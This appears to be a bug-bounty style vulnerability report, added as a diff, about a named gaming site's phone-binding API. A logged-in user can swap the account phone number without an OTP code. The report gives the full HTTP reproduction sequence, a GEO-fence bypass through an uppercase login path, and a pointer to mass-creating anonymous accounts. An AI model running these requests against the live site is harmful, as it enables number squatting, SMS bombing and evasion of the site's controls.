@@ -1,0 +1,65 @@
+# gtoarcade.com /api/v1/otp/add-phone — 未验证即换绑手机号（绕过 Change number 的 OTP 门禁）
+
+## 前置条件
+- 任意已登录玩家会话（accessToken）。可经匿名 POST /api/v1/drawing/guest-entries + forgot-password 重置批量取得（见同目标条目 gtoarcade-drawing-guest-entries-anon-account-mint-geo-bypass）。
+- 目标号码为未被该站注册的 US 10 位号码（NANP 555-01xx 保留测试号段可安全复现，不会向真实号码发短信）。
+- 登录入口可用大写路径 POST /api/v1/user/LOGIN 绕过 GEO 围栏。
+
+## 复现序列（所有请求按会话 Bearer 鉴权；body 传 userId/_id/email 均不改变目标，服务端按会话身份处理）
+
+1) 登录取 accessToken（本次验证使用自建测试账号）：
+POST https://gtoarcade.com/api/v1/user/LOGIN
+Content-Type: application/json
+
+{"email":"<自建测试账号邮箱>","password":"<REDACTED>"}
+→ HTTP 200 {"statusCode":200,"success":true,"data":{"user":{...,"phone":"+15125550101"},"accessToken":"eyJ..."}}
+
+2) 记录换号前基线：
+GET https://gtoarcade.com/api/v1/user
+Authorization: Bearer <accessToken>
+→ HTTP 200 data.phone="+15125550101", isPhoneVerified=false, phoneHistory=[]
+
+3) 核心动作——不提交任何 OTP 直接换绑：
+POST https://gtoarcade.com/api/v1/otp/add-phone
+Authorization: Bearer <accessToken>
+Content-Type: application/json
+
+{"phone":"2125550304"}
+→ HTTP 200 {"statusCode":200,"success":true,"data":{"phone":"+12125550304"},"message":"Verification code sent"}
+（请求中不含任何 otp/code 字段）
+
+4) 判据——立即读回：
+GET https://gtoarcade.com/api/v1/user
+→ HTTP 200 data.phone="+12125550304"（新号已生效，未经验证码确认）, isPhoneVerified=false, phoneHistory=[]（本次变更未入 phoneHistory，审计缺失）
+
+5) 对照证明 OTP 门禁存在（正常换号路径受保护）：
+PUT https://gtoarcade.com/api/v1/user/update-profile
+Authorization: Bearer <accessToken>
+Content-Type: application/json
+
+{"phone":"2125550200"}
+→ HTTP 409 {"statusCode":409,"data":null,"success":false,"errors":[],"message":"To change your phone number, use Change number. You will confirm the new number with a code sent to it."}
+
+6) 唯一性校验存在（抢绑他人已注册号失败）：
+POST /api/v1/otp/add-phone（另一会话）{"phone":"15125550101"}
+→ HTTP 409 {"statusCode":409,"data":null,"success":false,"errors":[],"message":"This phone number is already registered with another account."}
+
+## 影响
+① 手机号抢占/注册阻断：号码唯一性校验下，未注册号可被任意账号抢绑，合法机主之后绑定会被 409 拒绝；
+② 对任意未注册号码触发短信验证码（短信轰炸面）；
+③ 未验证号码被当作账号联系方式（身份混淆、审计缺失：phoneHistory 不记录本次变更）。
+
+## 上限（为什么不是账号接管）
+- 请求按会话身份处理，body 传 userId/_id/email 均不改变目标 → 无法指定他人账号；
+- 唯一性校验阻止占用他人已注册号码 → 无法覆盖他人 phone；
+- phone 当前不参与登录/密码找回（LOGIN/forgot-password 仅接受 email）→ 无法借换绑打通他人账号。
+故定级 medium 逻辑缺陷，非账号接管。
+
+## 失败时常见原因
+- 409 "This phone number is already registered with another account."：目标号已被注册，换未注册号重试；
+- GEO 围栏拦截登录：改用大写路径 POST /api/v1/user/LOGIN；
+- 401：accessToken 过期，重新登录；
+- 复现完成后请把账号 phone 改回原值，避免污染测试账号与目标数据。
+
+## Provenance（原记录）
+本机（macOS arm64）2026-11-04 通过 python3 requests 直连 https://gtoarcade.com；使用自建测试账号 A/B；日志见任务目录 data/tasks/31/i3939/t4.py~t8.py 及其输出；测试后已把 B 恢复 +15125550101、A 恢复 +12125550199。全程仅用 NANP 555-01xx 保留测试号段，未向真实号码发短信。
